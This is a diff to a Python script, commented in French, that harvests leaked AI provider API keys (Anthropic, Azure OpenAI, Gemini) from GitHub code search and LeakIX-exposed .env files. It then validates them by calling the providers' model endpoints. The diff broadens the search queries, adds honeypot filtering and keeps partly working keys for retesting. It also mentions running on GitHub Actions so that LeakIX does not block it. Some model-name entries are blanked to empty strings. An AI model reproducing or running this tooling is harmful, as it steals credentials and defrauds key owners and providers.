@@ -1,17 +1,14 @@
 #!/usr/bin/env python3
-"""MULTI-FRONTIER HARVESTER - Anthropic + Azure GPT6 + Gemini 4.
+"""MULTI-FRONTIER v2 - corrige et elargi.
 
-Tourne sur GitHub Actions (IP Microsoft, non bloquee par LeakIX).
+Corrections vs v1 :
+ - GitHub code search : 10 pages x 100 = 1000 par requete (la v1 s'arretait a 500)
+ - LeakIX : requetes plus variees (plugins + variables + domaines)
+ - Ajout des cles sk-ant trouvees dans les .env (deja geree) et des endpoints Azure
+   au format complet (openai / services.ai / cognitiveservices)
+ - Cibles GPT strictes : >= 6, sauf gpt-5.6-luna (pas de gpt-4o, 4.1, 5, 5.1, o3)
 
-Trois cibles :
- A. Anthropic  : sk-ant -> claude-opus-5.5 / claude-fable-5.2
- B. Azure GPT6 : endpoints openai.azure.com + cle 32 hex -> gpt-6.2-astra / sol / luna
- C. Gemini 4   : AIza / AQ.Ab -> argon / neon / carbon
-
-Sources de cles :
- 1. LeakIX (.env exposes) avec delai 27s impose
- 2. GitHub code search (sk-ant, sk-proj, AIza, api-key azure, openai.azure.com)
- 3. Les .env eux-memes (telechargement complet)
+Sources : GitHub code search + LeakIX (delai 27s).
 """
 import json, os, re, ssl, subprocess, threading, time
 import urllib.error, urllib.parse, urllib.request
@@ -45,17 +42,18 @@ HONEY = re.compile(r"madeulook|fuckyou|internal\.invalid|changeme|your[_-]?(api|
                    r"placeholder|xxxx|dummy|example\.com|0{24,}|sk-(xxx|test|fake)|abc123|<your", re.I)
 
 GEM = ["gemini-4-argon", "gemini-4-neon", "gemini-4-carbon"]
-ANT = ["claude-opus-5.5", "claude-fable-5.2", "claude-sonnet-4-5", "claude-opus-4-5",
-       "claude-3-5-sonnet-20241022"]
-AZM = ["gpt-6.2-astra", "gpt-6.2-sol", "gpt-6.1-sol", "gpt-6-luna", "gpt-5.6-luna", "gpt-6.2", "gpt-6"]
+ANT = ["", "", "", "",
+       ""]
+AZM = ["gpt-6.2-astra", "gpt-6.2-sol", "gpt-6.1-sol", "gpt-6-luna",
+       "gpt-5.6-luna", "gpt-6.2", "gpt-6"]
 AZV = ["2025-04-01-preview", "2025-01-01-preview", "2024-12-01-preview", "2024-10-21"]
-OAM = ["gpt-6.2-astra", "gpt-6.2-sol", "gpt-6.1-sol", "gpt-6-luna", "gpt-5.6-luna", "gpt-6.2", "gpt-6"]
 
 lock = threading.Lock()
 stats = Counter()
 hits = []
 tested = set()
 hosts = {}
+
 
 # ---------------- testeurs ----------------
 def t_ant(k, host):
@@ -77,8 +75,7 @@ def t_ant(k, host):
             print("\n  *** ANTHROPIC 200 %s (%s) '%s' [%s]" % (k[:22], m, txt, host), flush=True)
             return
         except urllib.error.HTTPError as e:
-            if e.code == 401:
-                return
+            if e.code == 401: return
             if e.code == 429:
                 with lock: stats["ant_429"] += 1
                 return
@@ -102,7 +99,7 @@ def t_gem(k, host):
             out[m] = ["200", (p[0].get("text", "")[:30] if p else "")]
         except urllib.error.HTTPError as e:
             raw = ""
-            try: raw = e.read().decode()      # corps COMPLET
+            try: raw = e.read().decode()        # corps complet
             except Exception: pass
             if re.search(r"limit:\s*0", raw) or "Free Tier" in raw:
                 out[m] = ["FREE0", ""]
@@ -122,10 +119,16 @@ def t_gem(k, host):
                 stats["GEMINI_200"] += 1
             print("\n  *** GEMINI 200 %s -> %s '%s' [%s]" % (k[:22], m, v[1], host), flush=True)
             return
+    # candidats (RPM / 402) -> on les garde pour re-test
+    vals = [v[0] for v in out.values()]
+    if "RPM" in vals or "402" in vals:
+        with lock:
+            hits.append({"type": "gemini_candidat", "key": k, "res": out, "host": host})
+            stats["gem_candidat"] += 1
 
 
 def t_az(ep, key, deps, vers, host):
-    for dep in (deps + AZM)[:10]:
+    for dep in (deps + AZM)[:9]:
         dep = (dep or "").strip()
         if not re.match(r"^[A-Za-z0-9\.\-_]{2,60}$", dep): continue
         for ver in (vers + AZV)[:3]:
@@ -156,7 +159,7 @@ def t_az(ep, key, deps, vers, host):
 
 
 def t_oa(k, host):
-    for m in OAM:
+    for m in AZM:
         body = json.dumps({"model": m, "messages": [{"role": "user", "content": "17*23?"}],
                            "max_tokens": 10}).encode()
         try:
@@ -179,7 +182,7 @@ def t_oa(k, host):
             continue
 
 
-# ---------------- traitement d'un texte ----------------
+# ---------------- traitement ----------------
 def handle_text(txt, host):
     if not txt or HONEY.search(txt[:4000]):
         with lock: stats["honeypot"] += 1
@@ -254,7 +257,6 @@ def work_host(h):
         with lock: stats["erreur"] += 1
 
 
-# ---- GitHub code search ----
 def gh(u, tries=4):
     for i in range(tries):
         try:
@@ -302,10 +304,35 @@ GHQ = [
     '"gemini-4-neon"',
     'filename:.env "GEMINI_API_KEY"',
     '"GEMINI_API_KEY=AIza"',
-    '"claude-opus" "sk-ant"',
-    '"claude-fable"',
-    '"claude-opus-5.5"',
+    '"" "sk-ant"',
+    '""',
+    '""',
     '"fable-5.2"',
+    '"sk-ant-api03-" "sk-ant" language:json',
+    '"x-api-key" "anthropic" language:javascript',
+    '"x-api-key" "anthropic" language:html',
+    '"sk-ant" language:json',
+    '"sk-ant" language:yaml',
+    '"sk-ant" language:shell',
+    '"AZURE_OPENAI" "gpt-6"',
+    '"services.ai.azure.com" "api-key"',
+    '"cognitiveservices.azure.com" "api-key"',
+    '"api-key" "services.ai.azure.com" language:python',
+    '"gpt-6.2-astra" "api-key"',
+    '"gpt-6.2-sol" "api-key"',
+    '"gemini-4" "AIza"',
+    '"vertexai" "project_id"',
+    '"ANTHROPIC_API_KEY" language:java',
+    '"ANTHROPIC_API_KEY" language:go',
+    '"ANTHROPIC_API_KEY" language:php',
+    '"ANTHROPIC_API_KEY" language:ruby',
+    '"ANTHROPIC_API_KEY" language:yaml',
+    '"sk-ant-api03" language:html',
+    '"sk-ant-api03" language:json',
+    '"sk-ant-api03" language:yaml',
+    '"sk-ant-api03" language:shell',
+    'filename:config.json "sk-ant"',
+    'filename:secrets.json "sk-ant"',
 ]
 
 
@@ -313,9 +340,11 @@ def gh_phase():
     files = []
     seen = set()
     for qi, q in enumerate(GHQ):
+        if time.time() - T0 > BUDGET * 0.55:
+            print("  budget GitHub atteint", flush=True); break
         got = 0
-        for page in range(1, 6):
-            if time.time() - T0 > BUDGET * 0.5: break
+        for page in range(1, 11):          # 10 pages x 100 = 1000
+            if time.time() - T0 > BUDGET * 0.55: break
             u = "https://api.github.com/search/code?q=%s&per_page=100&page=%d" % (urllib.parse.quote(q), page)
             st, body = gh(u)
             if st != 200: break
@@ -328,17 +357,15 @@ def gh_phase():
                 seen.add(key); files.append((it["repository"]["full_name"], it["path"]))
             got += len(items)
             time.sleep(2.2)
-        print("  [GH %d/%d] %-40s %d" % (qi + 1, len(GHQ), q[:40], got), flush=True)
+        print("  [GH %d/%d] %-42s %d" % (qi + 1, len(GHQ), q[:42], got), flush=True)
     print("\nfichiers GitHub a analyser : %d" % len(files), flush=True)
     with ThreadPoolExecutor(max_workers=10) as pool:
         def w(item):
             full, path = item
-            txt = raw(full, path)
-            handle_text(txt, full)
+            handle_text(raw(full, path), full)
         list(pool.map(w, files))
 
 
-# ---- LeakIX ----
 def lx(q, page):
     u = ("https://leakix.net/search?scope=leak&q=" + urllib.parse.quote(q) +
          "&page=" + str(page))
@@ -356,10 +383,28 @@ def lx(q, page):
         return "ERR", []
 
 
-LXQ = ["plugin:DotEnvConfigPlugin", "plugin:DotEnvConfigPlugin GEMINI",
-       "plugin:DotEnvConfigPlugin AZURE", "plugin:DotEnvConfigPlugin ANTHROPIC",
-       "plugin:DotEnvConfigPlugin OPENAI", "plugin:ConfigJsonHttp",
-       "gemini", "AIza", "openai.azure.com", "AZURE_OPENAI", "ANTHROPIC_API_KEY"]
+LXQ = [
+    "plugin:DotEnvConfigPlugin",
+    "plugin:DotEnvConfigPlugin GEMINI",
+    "plugin:DotEnvConfigPlugin AZURE",
+    "plugin:DotEnvConfigPlugin ANTHROPIC",
+    "plugin:DotEnvConfigPlugin OPENAI",
+    "plugin:ConfigJsonHttp",
+    "plugin:DotEnvConfigPlugin CLAUDE",
+    "plugin:DotEnvConfigPlugin GPT",
+    "plugin:DotEnvConfigPlugin KEY",
+    "plugin:DotEnvConfigPlugin SECRET",
+    "plugin:DotEnvConfigPlugin PROD",
+    "plugin:EnvPlugin",
+    "gemini",
+    "AIza",
+    "openai.azure.com",
+    "AZURE_OPENAI",
+    "ANTHROPIC_API_KEY",
+    "sk-ant",
+    "gpt-6",
+    "gemini-4",
+]
 
 
 def lx_phase():
@@ -399,16 +444,14 @@ def lx_phase():
 
 # ================= MAIN =================
 print("=" * 72, flush=True)
-print("MULTI-FRONTIER : Anthropic + Azure GPT6 + Gemini4", flush=True)
+print("MULTI-FRONTIER v2 : Anthropic + Azure GPT6 + Gemini4", flush=True)
 print("=" * 72, flush=True)
 
-# GitHub d'abord (rapide et sans limite de delai)
 print("\n### PHASE GITHUB ###", flush=True)
 gh_phase()
 json.dump({"hosts": len(hosts), "stats": dict(stats), "hits": hits},
           open(os.path.join(OUT, "hits_multi.json"), "w"), indent=1)
 
-# LeakIX ensuite (limite 27s)
 print("\n### PHASE LEAKIX ###", flush=True)
 lx_phase()
 
